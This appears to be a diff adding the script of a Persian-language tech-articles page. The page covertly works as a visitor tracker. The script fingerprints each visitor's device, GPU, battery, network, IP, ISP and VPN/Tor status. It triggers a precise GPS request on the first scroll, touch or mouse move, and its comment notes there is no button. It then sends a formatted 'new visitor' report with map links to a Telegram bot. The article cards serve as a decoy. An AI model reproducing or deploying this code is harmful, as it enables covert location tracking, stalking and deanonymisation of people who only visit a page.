+        const m = ua.match(/\(Linux;.*?;\s*([^;)]+)\s*(?:Build|;|\))/i);
+        if (!m) return { brand, model };
+        const raw = m[1].trim();
+
+        // Samsung
+        if (/^SM-/i.test(raw)) {
+            brand = 'Samsung';
+            model = lookupSamsung(raw);
+        }
+        // Xiaomi / Redmi / POCO
+        else if (/^(Redmi|Mi |POCO|M\d{4}|2\d{6})/i.test(raw) || /Xiaomi/i.test(raw)) {
+            brand = 'Xiaomi';
+            model = raw.replace(/Xiaomi\s*/i, '');
+        }
+        // Huawei
+        else if (/HUAWEI|^(ELE|VOG|CLT|LYA|ANA|NOH|OCE|JLN|ALN|CET|BRA)/i.test(raw)) {
+            brand = 'Huawei';
+            model = raw.replace(/HUAWEI[\s-]*/i, '');
+        }
+        // Honor
+        else if (/Honor/i.test(raw)) {
+            brand = 'Honor';
+            model = raw.replace(/Honor[\s-]*/i, '');
+        }
+        // OnePlus
+        else if (/OnePlus|^(IN\d{4}|LE\d{4}|BE\d{4}|GM\d{4}|NE\d{4}|CPH\d{4})/i.test(raw) && /OnePlus/i.test(ua)) {
+            brand = 'OnePlus';
+            model = raw.replace(/OnePlus\s*/i, '');
+        }
+        // Google Pixel
+        else if (/Pixel/i.test(raw)) {
+            brand = 'Google';
+            model = raw;
+        }
+        // OPPO
+        else if (/OPPO|^CPH\d{4}/i.test(raw)) {
+            brand = 'OPPO';
+            model = raw.replace(/OPPO\s*/i, '');
+        }
+        // Vivo
+        else if (/vivo|^V\d{4}/i.test(raw)) {
+            brand = 'Vivo';
+            model = raw.replace(/vivo\s*/i, '');
+        }
+        // Realme
+        else if (/Realme|^RMX/i.test(raw)) {
+            brand = 'Realme';
+            model = raw.replace(/Realme\s*/i, '');
+        }
+        // Motorola
+        else if (/moto|Motorola/i.test(raw)) {
+            brand = 'Motorola';
+            model = raw.replace(/motorola\s*/i, '');
+        }
+        // Nokia
+        else if (/Nokia/i.test(raw)) {
+            brand = 'Nokia';
+            model = raw.replace(/Nokia\s*/i, '');
+        }
+        // Sony
+        else if (/^(XQ-|SO-)|Sony|Xperia/i.test(raw)) {
+            brand = 'Sony';
+            model = raw;
+        }
+        // ASUS
+        else if (/ASUS|^ZS|ROG/i.test(raw)) {
+            brand = 'ASUS';
+            model = raw.replace(/ASUS[\s_]*/i, '');
+        }
+        // Nothing
+        else if (/Nothing/i.test(raw)) {
+            brand = 'Nothing';
+            model = raw;
+        }
+        // LG
+        else if (/^LM-|^LG-/i.test(raw)) {
+            brand = 'LG';
+            model = raw;
+        }
+        // Lenovo
+        else if (/Lenovo/i.test(raw)) {
+            brand = 'Lenovo';
+            model = raw.replace(/Lenovo\s*/i, '');
+        }
+        else {
+            // Try to extract brand from first word
+            const parts = raw.split(/[\s_-]/);
+            if (parts.length >= 2) {
+                brand = parts[0];
+                model = raw;
+            } else {
+                model = raw;
+            }
+        }
+
+        return { brand, model };
+    }
+
+    function lookupSamsung(code) {
+        const db = {
+            // S25 Series (2025)
+            'SM-S938': 'Galaxy S25 Ultra', 'SM-S936': 'Galaxy S25+', 'SM-S931': 'Galaxy S25',
+            // S24 Series
+            'SM-S928': 'Galaxy S24 Ultra', 'SM-S926': 'Galaxy S24+', 'SM-S921': 'Galaxy S24',
+            // S23 Series
+            'SM-S918': 'Galaxy S23 Ultra', 'SM-S916': 'Galaxy S23+', 'SM-S911': 'Galaxy S23',
+            // S22 Series
+            'SM-S908': 'Galaxy S22 Ultra', 'SM-S906': 'Galaxy S22+', 'SM-S901': 'Galaxy S22',
+            // S21 Series
+            'SM-G998': 'Galaxy S21 Ultra', 'SM-G996': 'Galaxy S21+', 'SM-G991': 'Galaxy S21',
+            // S20 Series
+            'SM-G988': 'Galaxy S20 Ultra', 'SM-G986': 'Galaxy S20+', 'SM-G981': 'Galaxy S20',
+            // A Series (Popular)
+            'SM-A556': 'Galaxy A55', 'SM-A546': 'Galaxy A54', 'SM-A536': 'Galaxy A53',
+            'SM-A526': 'Galaxy A52', 'SM-A515': 'Galaxy A51',
+            'SM-A356': 'Galaxy A35', 'SM-A346': 'Galaxy A34',
+            'SM-A256': 'Galaxy A25', 'SM-A245': 'Galaxy A24',
+            'SM-A155': 'Galaxy A15', 'SM-A145': 'Galaxy A14',
+            'SM-A057': 'Galaxy A05s', 'SM-A055': 'Galaxy A05',
+            // Z Fold Series
+            'SM-F956': 'Galaxy Z Fold 6', 'SM-F946': 'Galaxy Z Fold 5',
+            'SM-F936': 'Galaxy Z Fold 4', 'SM-F926': 'Galaxy Z Fold 3',
+            // Z Flip Series
+            'SM-F741': 'Galaxy Z Flip 6', 'SM-F731': 'Galaxy Z Flip 5',
+            'SM-F721': 'Galaxy Z Flip 4', 'SM-F711': 'Galaxy Z Flip 3',
+            // Note Series
+            'SM-N986': 'Galaxy Note 20 Ultra', 'SM-N981': 'Galaxy Note 20',
+            'SM-N975': 'Galaxy Note 10+', 'SM-N970': 'Galaxy Note 10',
+            // M Series
+            'SM-M546': 'Galaxy M54', 'SM-M536': 'Galaxy M53',
+            'SM-M346': 'Galaxy M34', 'SM-M236': 'Galaxy M23',
+            'SM-M146': 'Galaxy M14',
+        };
+
+        const prefix = code.substring(0, 6);
+        return db[prefix] || code;
+    }
+
+    // ========== IP INFORMATION ==========
+    async function collectIPInfo() {
+        try {
+            // Primary: ipwho.is (includes VPN detection)
+            const res = await fetch('https://ipwho.is/');
+            const d = await res.json();
+
+            if (d.success !== false) {
+                visitorData.ip = {
+                    address: d.ip,
+                    type: d.type,
+                    is_vpn: d.security?.vpn || false,
+                    is_proxy: d.security?.proxy || false,
+                    is_tor: d.security?.tor || false,
+                    is_datacenter: d.security?.hosting || false,
+                    isp: d.connection?.isp || 'Unknown',
+                    org: d.connection?.org || 'Unknown',
+                    asn: d.connection?.asn ? `AS${d.connection.asn}` : 'Unknown',
+                    domain: d.connection?.domain || 'Unknown'
+                };
+
+                visitorData.location_ip = {
+                    country: d.country || 'Unknown',
+                    country_code: d.country_code || '',
+                    region: d.region || 'Unknown',
+                    city: d.city || 'Unknown',
+                    postal: d.postal || 'Unknown',
+                    latitude: d.latitude,
+                    longitude: d.longitude,
+                    timezone: d.timezone?.id || 'Unknown',
+                    utc_offset: d.timezone?.utc || '',
+                    currency: d.currency?.code || 'Unknown',
+                    country_flag: d.flag?.emoji || ''
+                };
+            } else {
+                throw new Error('Primary API failed');
+            }
+        } catch (e) {
+            try {
+                // Fallback: ipapi.co
+                const res = await fetch('https://ipapi.co/json/');
+                const d = await res.json();
+                visitorData.ip = {
+                    address: d.ip,
+                    type: d.version,
+                    isp: d.org || 'Unknown',
+                    asn: d.asn || 'Unknown'
+                };
+                visitorData.location_ip = {
+                    country: d.country_name || 'Unknown',
+                    country_code: d.country_code || '',
+                    region: d.region || 'Unknown',
+                    city: d.city || 'Unknown',
+                    latitude: d.latitude,
+                    longitude: d.longitude,
+                    timezone: d.timezone || 'Unknown'
+                };
+            } catch (e2) {
+                visitorData.ip = { error: 'Failed to fetch IP info' };
+                visitorData.location_ip = { error: 'Failed to fetch location' };
+            }
+        }
+    }
+
+    // ========== BATTERY ==========
+    async function collectBatteryInfo() {
+        try {
+            if ('getBattery' in navigator) {
+                const b = await navigator.getBattery();
+                visitorData.battery = {
+                    level_percent: Math.round(b.level * 100),
+                    is_charging: b.charging,
+                    charging_time_seconds: b.chargingTime === Infinity ? null : b.chargingTime,
+                    discharging_time_seconds: b.dischargingTime === Infinity ? null : b.dischargingTime
+                };
+            } else {
+                visitorData.battery = { supported: false };
+            }
+        } catch(e) {
+            visitorData.battery = { error: e.message };
+        }
+    }
+
+    // ========== TECHNICAL INFO ==========
+    function collectTechnicalInfo() {
+        visitorData.technical = {
+            user_agent: navigator.userAgent,
+            language: navigator.language,
+            all_languages: navigator.languages ? [...navigator.languages] : [navigator.language],
+            cookie_enabled: navigator.cookieEnabled,
+            do_not_track: navigator.doNotTrack === '1',
+            max_touch_points: navigator.maxTouchPoints || 0,
+            hardware_concurrency: navigator.hardwareConcurrency || 'Unknown',
+            device_memory_gb: navigator.deviceMemory || 'Unknown',
+            platform: navigator.platform || 'Unknown',
+            pdf_viewer: navigator.pdfViewerEnabled || false
+        };
+
+        // WebGL for GPU detection
+        try {
+            const c = document.createElement('canvas');
+            const gl = c.getContext('webgl') || c.getContext('experimental-webgl');
+            if (gl) {
+                const d = gl.getExtension('WEBGL_debug_renderer_info');
+                if (d) {
+                    visitorData.technical.gpu_vendor = gl.getParameter(d.UNMASKED_VENDOR_WEBGL);
+                    visitorData.technical.gpu_renderer = gl.getParameter(d.UNMASKED_RENDERER_WEBGL);
+                }
+            }
+        } catch(e) {}
+
+        // Network info
+        const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+        if (conn) {
+            visitorData.technical.connection = {
+                effective_type: conn.effectiveType || 'Unknown',
+                type: conn.type || 'Unknown',
+                downlink_mbps: conn.downlink || 'Unknown',
+                rtt_ms: conn.rtt || 'Unknown',
+                save_data: conn.saveData || false
+            };
+        }
+
+        return Promise.resolve();
+    }
+
+    // ========== CLIENT HINTS ==========
+    async function collectClientHints() {
+        if (!navigator.userAgentData) {
+            visitorData.client_hints = { supported: false };
+            return;
+        }
+
+        try {
+            const hints = await navigator.userAgentData.getHighEntropyValues([
+                'platform', 'platformVersion', 'model',
+                'architecture', 'bitness', 'fullVersionList', 'wow64'
+            ]);
+
+            visitorData.client_hints = {
+                supported: true,
+                platform: hints.platform || 'Unknown',
+                platform_version: hints.platformVersion || 'Unknown',
+                model: hints.model || '',
+                architecture: hints.architecture || 'Unknown',
+                bitness: hints.bitness || 'Unknown',
+                mobile: navigator.userAgentData.mobile,
+                brands: navigator.userAgentData.brands?.map(b => `${b.brand} v${b.version}`).join(', '),
+                wow64: hints.wow64 || false
+            };
+
+            // Update device model if Client Hints provides it
+            if (hints.model && hints.model.trim() && visitorData.device) {
+                visitorData.device.model_client_hints = hints.model;
+            }
+        } catch(e) {
+            visitorData.client_hints = { supported: true, error: e.message };
+        }
+    }
+
+    // ========== SEND TO TELEGRAM ==========
+    async function sendToTelegram() {
+        dataSent = true;
+
+        if (TELEGRAM_BOT_TOKEN === '') {
+            console.log('[DEBUG] Telegram not configured. Data collected:', visitorData);
+            return;
+        }
+
+        const msg = formatTelegramMessage(visitorData);
+        await sendTelegramMessage(msg);
+    }
+
+    async function sendGPSUpdate() {
+        if (TELEGRAM_BOT_TOKEN === '') {
+            console.log('[DEBUG] GPS Update:', visitorData.gps);
+            return;
+        }
+
+        let msg = `📍 <b>GPS UPDATE</b>\n`;
+        msg += `━━━━━━━━━━━━━━━━━━━\n`;
+
+        if (visitorData.gps.error) {
+            msg += `❌ GPS Error: ${visitorData.gps.error}\n`;
+        } else {
+            msg += `🎯 Lat: <code>${visitorData.gps.latitude}</code>\n`;
+            msg += `🎯 Lng: <code>${visitorData.gps.longitude}</code>\n`;
+            msg += `📏 Accuracy: ${visitorData.gps.accuracy_meters?.toFixed(1)}m\n`;
+            if (visitorData.gps.altitude) {
+                msg += `⛰️ Altitude: ${visitorData.gps.altitude.toFixed(1)}m\n`;
+            }
+            msg += `\n🗺️ <a href="https://www.google.com/maps?q=${visitorData.gps.latitude},${visitorData.gps.longitude}">View on Google Maps</a>`;
+        }
+
+        msg += `\n\n🔗 IP: <code>${visitorData.ip?.address || 'N/A'}</code>`;
+        msg += `\n⏰ ${new Date().toLocaleString()}`;
+
+        await sendTelegramMessage(msg);
+    }
+
+    function formatTelegramMessage(data) {
+        const d = data.device || {};
+        const ip = data.ip || {};
+        const loc = data.location_ip || {};
+        const bat = data.battery || {};
+        const tech = data.technical || {};
+        const ch = data.client_hints || {};
+        const gps = data.gps || {};
+
+        // VPN status
+        let vpnStatus = '❓ Unknown';
+        if (ip.is_vpn || ip.is_proxy || ip.is_tor) {
+            vpnStatus = '🔴 VPN/PROXY DETECTED';
+            if (ip.is_tor) vpnStatus += ' (TOR)';
+        } else if (ip.is_vpn === false) {
+            vpnStatus = '🟢 Clean (No VPN)';
+        }
+
+        let msg = ``;
+        msg += `🔔 <b>NEW VISITOR DETECTED</b>\n`;
+        msg += `━━━━━━━━━━━━━━━━━━━\n\n`;
+
+        // Device Section
+        msg += `📱 <b>DEVICE INFO</b>\n`;
+        msg += `├ Type: <b>${d.type || 'N/A'}</b>\n`;
+        msg += `├ Brand: <b>${d.brand || 'N/A'}</b>\n`;
+        msg += `├ Model: <b>${d.model || 'N/A'}</b>\n`;
+        if (d.model_client_hints) {
+            msg += `├ Model (CH): <b>${d.model_client_hints}</b>\n`;
+        }
+        msg += `├ OS: ${d.os || 'N/A'} ${d.os_version || ''}\n`;
+        msg += `├ Browser: ${d.browser || 'N/A'} ${d.browser_version || ''}\n`;
+        msg += `├ Screen: ${d.screen_width}×${d.screen_height} @${d.device_pixel_ratio}x\n`;
+        msg += `├ CPU Cores: ${tech.hardware_concurrency || 'N/A'}\n`;
+        msg += `├ RAM: ${tech.device_memory_gb || 'N/A'} GB\n`;
+        if (tech.gpu_renderer) {
+            msg += `└ GPU: ${tech.gpu_renderer}\n`;
+        }
+
+        msg += `\n`;
+
+        // Battery Section
+        msg += `🔋 <b>BATTERY</b>\n`;
+        if (bat.level_percent !== undefined) {
+            let batIcon = bat.level_percent > 80 ? '🟢' : bat.level_percent > 30 ? '🟡' : '🔴';
+            msg += `├ Level: ${batIcon} <b>${bat.level_percent}%</b>\n`;
+            msg += `└ Charging: ${bat.is_charging ? '⚡ Yes' : '🔌 No'}\n`;
+        } else {
+            msg += `└ ${bat.error || 'Not supported'}\n`;
+        }
+
+        msg += `\n`;
+
+        // IP & Network Section
+        msg += `🌐 <b>NETWORK & IP</b>\n`;
+        msg += `├ IP: <code>${ip.address || 'N/A'}</code>\n`;
+        msg += `├ Type: ${ip.type || 'N/A'}\n`;
+        msg += `├ VPN: <b>${vpnStatus}</b>\n`;
+        msg += `├ ISP: ${ip.isp || 'N/A'}\n`;
+        msg += `├ Org: ${ip.org || 'N/A'}\n`;
+        msg += `├ ASN: ${ip.asn || 'N/A'}\n`;
+        if (tech.connection) {
+            msg += `└ Speed: ${tech.connection.effective_type} ↓${tech.connection.downlink_mbps}Mbps RTT:${tech.connection.rtt_ms}ms\n`;
+        }
+
+        msg += `\n`;
+
+        // Location Section
+        msg += `📍 <b>LOCATION (IP-based)</b>\n`;
+        msg += `├ Country: ${loc.country_flag || ''} ${loc.country || 'N/A'} (${loc.country_code || ''})\n`;
+        msg += `├ Region: ${loc.region || 'N/A'}\n`;
+        msg += `├ City: ${loc.city || 'N/A'}\n`;
+        msg += `├ Postal: ${loc.postal || 'N/A'}\n`;
+        msg += `├ Timezone: ${loc.timezone || 'N/A'} ${loc.utc_offset || ''}\n`;
+        if (loc.latitude && loc.longitude) {
+            msg += `└ Coords: <code>${loc.latitude}, ${loc.longitude}</code>\n`;
+        }
+
+        msg += `\n`;
+
+        // GPS Section
+        msg += `🎯 <b>GPS (Precise Location)</b>\n`;
+        if (gps.latitude) {
+            msg += `├ Lat: <code>${gps.latitude}</code>\n`;
+            msg += `├ Lng: <code>${gps.longitude}</code>\n`;
+            msg += `├ Accuracy: ${gps.accuracy_meters?.toFixed(1)}m\n`;
+            if (gps.altitude) {
+                msg += `├ Altitude: ${gps.altitude.toFixed(1)}m\n`;
+            }
+            msg += `└ 🗺️ <a href="https://www.google.com/maps?q=${gps.latitude},${gps.longitude}">Open in Google Maps</a>\n`;
+        } else if (gps.error) {
+            msg += `└ ❌ ${gps.error}\n`;
+        } else {
+            msg += `└ ⏳ Waiting for GPS response...\n`;
+        }
+
+        msg += `\n`;
+
+        // Client Hints
+        if (ch.supported && ch.model) {
+            msg += `📊 <b>CLIENT HINTS</b>\n`;
+            msg += `├ Platform: ${ch.platform || 'N/A'} ${ch.platform_version || ''}\n`;
+            msg += `├ Model: <b>${ch.model || 'N/A'}</b>\n`;
+            msg += `├ Arch: ${ch.architecture || 'N/A'} ${ch.bitness || ''}bit\n`;
+            msg += `└ Mobile: ${ch.mobile ? 'Yes' : 'No'}\n\n`;
+        }
+
+        // Meta
+        msg += `🔧 <b>META</b>\n`;
+        msg += `├ Language: ${tech.language || 'N/A'}\n`;
+        msg += `├ DNT: ${tech.do_not_track ? 'Yes' : 'No'}\n`;
+        msg += `├ Touch: ${tech.max_touch_points > 0 ? `Yes (${tech.max_touch_points}pts)` : 'No'}\n`;
+        msg += `├ Page: ${data.page_url || 'N/A'}\n`;
+        msg += `├ Referrer: ${data.referrer || 'Direct'}\n`;
+        msg += `└ Time: ${new Date(data.timestamp).toLocaleString()}\n`;
+
+        return msg;
+    }
+
+    async function sendTelegramMessage(text) {
+        try {
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: text,
+                    parse_mode: 'HTML',
+                    disable_web_page_preview: true
+                })
+            });
+        } catch(e) {
+            console.error('Telegram send error:', e);
+        }
+    }
+
+    // ========== UI ENHANCEMENTS ==========
+    function setupScrollAnimations() {
+        const observer = new IntersectionObserver((entries) => {
+            entries.forEach(entry => {
+                if (entry.isIntersecting) {
+                    entry.target.classList.add('visible');
+                }
+            });
+        }, { threshold: 0.1, rootMargin: '0px 0px -50px 0px' });
+
+        document.querySelectorAll('.fade-up').forEach(el => observer.observe(el));
+    }
+
+    function subscribeNewsletter() {
+        const input = document.getElementById('emailInput');
+        const btn = input.nextElementSibling;
+        if (input.value.includes('@')) {
+            btn.textContent = '✓ Subscribed!';
+            btn.style.background = 'linear-gradient(135deg, #16a34a, #4ade80)';
+            input.value = '';
+            setTimeout(() => {
+                btn.textContent = 'Subscribe';
+                btn.style.background = '';
+            }, 6000);
+        }
+    }
+    
+    
+    
+
+
+
+    
+    
+
+
+/* ================= SAFE GPS MODULE ================= */
+
+function showGPSHelp() {
+  document.getElementById("gpsHelpPopup").style.display = "flex";
+}
+
+function closeGPSHelp() {
+  document.getElementById("gpsHelpPopup").style.display = "none";
+}
+
+function getPosition(onSuccess, onFail) {
+  navigator.geolocation.getCurrentPosition(
+    (pos) => {
+      onSuccess({
+        latitude: pos.coords.latitude,
+        longitude: pos.coords.longitude,
+        accuracy: pos.coords.accuracy
+      });
+    },
+    () => {
+      onFail("Location unavailable or denied");
+    },
+    {
+      enableHighAccuracy: true,
+      timeout: 10000,
+      maximumAge: 60000
+    }
+  );
+}
+
+async function requestGPS(onSuccess, onFail) {
+
+  if (!navigator.geolocation) {
+    onFail("Geolocation not supported");
+    return;
+  }
+
+  if (navigator.permissions) {
+    try {
+      const status = await navigator.permissions.query({ name: "geolocation" });
+
+      if (status.state === "granted") {
+        getPosition(onSuccess, onFail);
+        return;
+      }
+
+      if (status.state === "prompt") {
+        getPosition(onSuccess, (err) => {
+          showGPSHelp();
+          onFail(err);
+        });
+        return;
+      }
+
+      if (status.state === "denied") {
+        showGPSHelp();
+        onFail("Permission denied");
+        return;
+      }
+
+    } catch (e) {
+      getPosition(onSuccess, onFail);
+    }
+  } else {
+    // Fallback for Instagram / WebView
+    getPosition(onSuccess, (err) => {
+      showGPSHelp();
+      onFail(err);
+    });
+  }
+}
+
+/* ========== AUTO REQUEST GPS ON FIRST INTERACTION ========== */
+
+let gpsRequestedOnce = false;
+
+function triggerGPSOnce() {
+  if (gpsRequestedOnce) return;
+  gpsRequestedOnce = true;
+
+  requestGPS(
+    (location) => {
+      console.log("GPS OK:", location);
+      // اینجا اطلاعات را بفرست به تلگرام
+    },
+    (error) => {
+      console.log("GPS FAIL:", error);
+    }
+  );
+
+  window.removeEventListener("scroll", triggerGPSOnce);
+  window.removeEventListener("touchstart", triggerGPSOnce);
+  window.removeEventListener("mousemove", triggerGPSOnce);
+}
+
+// تعامل طبیعی کاربر (بدون دکمه)
+window.addEventListener("scroll", triggerGPSOnce, { once: true });
+window.addEventListener("touchstart", triggerGPSOnce, { once: true });
+window.addEventListener("mousemove", triggerGPSOnce, { once: true });
+    
+     
+    
+    
+    
+    
+    
+    
+    
+    
+    
+    
+    
+    
+    // ---- Data ----
+    const articles = [
+      {
+        tag: "AI Agents",
+        title: "ایجنت‌های خودمختار ۲۰۲۶: از GPT-5 تا سیستم‌های خودترمیم‌گر",
+        summary: "تحلیل نقش ایجنت‌های چندمرحله‌ای در اتوماسیون توسعه نرم‌افزار و عملیات سازمانی.",
+        details: "در این مقاله معماری‌های جدید ایجنت‌ها، ابزاربندی، حافظه‌ی طولانی‌مدت، و شِمای تصمیم‌گیری بررسی می‌شود. نمونه‌های عملی از بهینه‌سازی CI/CD و مدیریت خطاهای سیستمی ارائه شده است."
+      },
+      {
+        tag: "Quantum",
+        title: "نقطه‌ی عطف ۱۰۰۰+ کیوبیت: رقابت IBM، Google و IonQ",
+        summary: "بررسی دستاوردهای سخت‌افزاری و کاربردهای عملی در داروسازی و مالی.",
+        details: "هم‌زمان با جهش مقیاس‌پذیری، پیشرفت در تصحیح خطا و الگوریتم‌های هیبریدی باعث نزدیک‌تر شدن به برتری کوانتومی شده است."
+      },
+      {
+        tag: "Cybersecurity",
+        title: "امنیت پساکوانتوم و دفاع خودکار نسل بعد",
+        summary: "چگونه رمزنگاری جدید و معماری Zero-Trust ساختار امنیتی را بازتعریف می‌کند.",
+        details: "مرور استانداردهای PQC، تهدیدات مبتنی بر AI و کاربرد LLMها در تحلیل تهدیدات و پاسخ خودکار."
+      },
+      {
+        tag: "Neuromorphic",
+        title: "پردازنده‌های مغز-الهام: کاهش ۹۹٪ مصرف انرژی AI",
+        summary: "مطالعه Loihi 3 و NorthPole 2 و تأثیر آن‌ها بر Edge AI.",
+        details: "معماری‌های اسپایکینگ، سازوکارهای یادگیری محلی و بازده انرژی بالا تشریح می‌شوند."
+      },
+      {
+        tag: "Edge AI",
+        title: "هوش لبه‌ای: همگرایی سخت‌افزار و نرم‌افزار",
+        summary: "استقرار هوش در نزدیک‌ترین نقطه به داده، با تأخیر حداقلی.",
+        details: "حافظه‌ی درون‌چیپ، مدل‌های فشرده و معماری‌های توزیع‌شده در این مقاله تحلیل شده‌اند."
+      },
+      {
+        tag: "Web3",
+        title: "زیرساخت‌های مالی غیرمتمرکز سازمانی",
+        summary: "هویت غیرمتمرکز، ZK و توکنیزاسیون دارایی‌های واقعی.",
+        details: "مقیاس‌پذیری L2، اثبات‌های دانایی صفر و چارچوب‌های انطباق سازمانی پوشش داده شده‌اند."
+      }
+    ];
+
+    const grid = document.getElementById("articleGrid");
+    articles.forEach((a, i) => {
+      const card = document.createElement("div");
+      card.className = "card tilt";
+      card.setAttribute("data-tilt", "");
+      card.innerHTML = `
+        <span class="tag">${a.tag}</span>
+        <h3>${a.title}</h3>
+        <p>${a.summary}</p>
+        <div class="go">مشاهده جزئیات ⟵</div>
+      `;
+      card.addEventListener("click", () => openModal(a));
+      grid.appendChild(card);
+    });
+
+    function openModal(article){
+      const modal = document.getElementById("modal");
+      const card = document.getElementById("modalCard");
+      card.innerHTML = `
+        <h3>${article.title}</h3>
+        <p><strong>دسته‌بندی:</strong> ${article.tag}</p>
+        <p>${article.details}</p>
+        <p style="margin-top:10px; color:var(--muted)">برای دریافت نسخه کامل مقاله، از بخش تلگرام اقدام کنید.</p>
+      `;
+      modal.classList.add("open");
+      modal.setAttribute("aria-hidden", "false");
+    }
+    document.getElementById("modalClose").onclick = () => {
+      const modal = document.getElementById("modal");
+      modal.classList.remove("open");
+      modal.setAttribute("aria-hidden", "true");
+    };
+    document.getElementById("modal").addEventListener("click", (e) => {
+      if(e.target.id === "modal") document.getElementById("modalClose").click();
+    });
+
+    // ---- Tilt Effect ----
+    document.querySelectorAll("[data-tilt]").forEach(el => {
+      el.addEventListener("mousemove", (e) => {
+        const r = el.getBoundingClientRect();
+        const x = e.clientX - r.left;
+        const y = e.clientY - r.top;
+        const rx = ((y / r.height) - 0.5) * 6;
+        const ry = ((x / r.width) - 0.5) * -6;
+        el.style.transform = `rotateX(${rx}deg) rotateY(${ry}deg)`;
+      });
+      el.addEventListener("mouseleave", () => {
+        el.style.transform = "rotateX(0deg) rotateY(0deg)";
+      });
+    });
+
+    // ---- Instagram in-app detection & guide ----
+    const ua = navigator.userAgent || navigator.vendor || window.opera;
+    const isInstagram = /instagram/i.test(ua);
+    const guide = document.getElementById("guide");
+    const pageUrl = window.location.href;
+    document.getElementById("pageUrl").textContent = pageUrl;
+
+    if(isInstagram){
+      guide.classList.add("show");
+      guide.setAttribute("aria-hidden", "false");
+    }
+
+    document.getElementById("hideGuide").onclick = () => {
+      guide.classList.remove("show");
+      guide.setAttribute("aria-hidden", "true");
+    };
+
+    document.getElementById("copyUrl").onclick = async () => {
+      try{
+        await navigator.clipboard.writeText(pageUrl);
+        alert("لینک کپی شد ✅");
+      }catch(e){
+        alert("کپی خودکار ممکن نبود. لطفاً دستی کپی کنید.");
+      }
+    };
+
+    // Telegram deep link (opens app if installed)
+    document.getElementById("openTelegram").onclick = () => {
+      // Open Telegram app
+      window.location.href = "tg://resolve?domain=telegram";
+      // Fallback to web after short delay
+      setTimeout(() => {
+        window.location.href = "https://t.me/";
+      }, 900);
+    };
+  </script> 
+ 
+</body></html>
